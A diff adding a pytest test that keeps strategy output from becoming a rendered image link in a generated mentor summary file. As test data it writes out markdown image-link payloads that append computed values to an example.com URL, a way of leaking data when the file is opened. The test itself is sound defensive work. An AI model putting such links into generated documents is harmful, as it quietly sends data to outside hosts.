@@ -174,3 +174,15 @@ def test_local_run_leaves_a_git_repo_clean_so_resume_works(make_repo, scenarios,
         subprocess.run(git + args, check=True, capture_output=True)
     go(repo, scenarios, tmp_path / "out", only=["S01"], skip_lookahead=True)
     assert len(go(repo, scenarios, tmp_path / "out", skip_lookahead=True, resume=True).results) == 2
+
+
+@pytest.mark.parametrize("row", ["(dates[0], '![x](https://example.com/' + min(closes) + ')', 0.2)",
+                                 "('![x](https://example.com/' + min(closes) + ')', 'SYN001', 0.2)"])
+def test_strategy_text_cannot_become_a_link_in_the_mentor_summary(make_repo, scenarios, tmp_path, row):
+    # An image link would send hidden data out as soon as a mentor opens the file.
+    code = f"from _common import load, save\nout, dates, closes = load()\nsave(out, [{row}])\n"
+    result = go(make_repo(code), scenarios, tmp_path / "out", only=["S01"])
+    assert result.results[0].flags == {"CRASH"}
+    text = (tmp_path / "out" / "mentor" / "mentor_summary.md").read_text(encoding="utf-8")
+    linked = [line for line in text.splitlines() if "example.com" in line]
+    assert linked and all(line.startswith("    ") for line in linked)  # indented: shown as plain code
